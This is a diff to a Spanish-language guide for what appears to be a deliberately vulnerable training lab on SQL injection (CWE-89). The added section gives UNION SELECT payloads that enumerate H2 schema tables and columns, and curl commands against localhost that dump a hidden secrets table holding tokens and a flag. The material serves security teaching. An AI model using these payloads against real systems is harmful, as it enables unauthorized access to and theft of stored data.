@@ -144,7 +144,24 @@ curl -s -X POST http://localhost:8080/api/users/login \
 
 ### Parte 2 (Día 2): UNION-Based & Blind SQLi
 1. **Buscador del directorio (`GET /api/users/search?username=...`)**:
-   - **Objetivo del ataque**: Exfiltrar registros de una tabla secundaria oculta (`audit_secrets`, con tokens internos y la flag) combinando resultados con `UNION SELECT` (4 columnas + 1 literal para empatar las 5 columnas de la consulta original):
+   - **Objetivo del ataque**: Exfiltrar registros de una tabla secundaria oculta (`audit_secrets`, con tokens internos y la flag) combinando resultados con `UNION SELECT` (4 columnas + 1 literal para empatar las 5 columnas de la consulta original).
+   - **Reconocimiento previo (tablas y columnas en H2)**: pegá cualquiera de estos payloads en la interfaz web (**Acceso y directorio (CWE-89)** → **2. Directorio UNION (Día 2)** → campo **Consulta de usuario o carga UNION**), o envialos por `curl`. Como la primera columna de `users` (`id`) es numérica, la posición 1 del `UNION SELECT` debe ser un número (`1` o `ORDINAL_POSITION`):
+   ```sql
+   -- Listar las tablas disponibles (para pegar en el campo de búsqueda):
+   ' UNION SELECT 1, TABLE_NAME, TABLE_SCHEMA, '4', '5' FROM INFORMATION_SCHEMA.TABLES--
+
+   -- Listar las columnas de AUDIT_SECRETS (para pegar en el campo de búsqueda):
+   ' UNION SELECT ORDINAL_POSITION, COLUMN_NAME, DATA_TYPE, '4', '5' FROM INFORMATION_SCHEMA.COLUMNS WHERE TABLE_NAME='AUDIT_SECRETS'--
+   ```
+   ```bash
+   # Mismas consultas por curl:
+   curl -s --get "http://localhost:8080/api/users/search" \
+     --data-urlencode "username=' UNION SELECT 1, TABLE_NAME, TABLE_SCHEMA, '4', '5' FROM INFORMATION_SCHEMA.TABLES--"
+
+   curl -s --get "http://localhost:8080/api/users/search" \
+     --data-urlencode "username=' UNION SELECT ORDINAL_POSITION, COLUMN_NAME, DATA_TYPE, '4', '5' FROM INFORMATION_SCHEMA.COLUMNS WHERE TABLE_NAME='AUDIT_SECRETS'--"
+   ```
+   - **Exfiltración de `audit_secrets`**:
    ```bash
    curl -s --get "http://localhost:8080/api/users/search" \
      --data-urlencode "username=' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--"
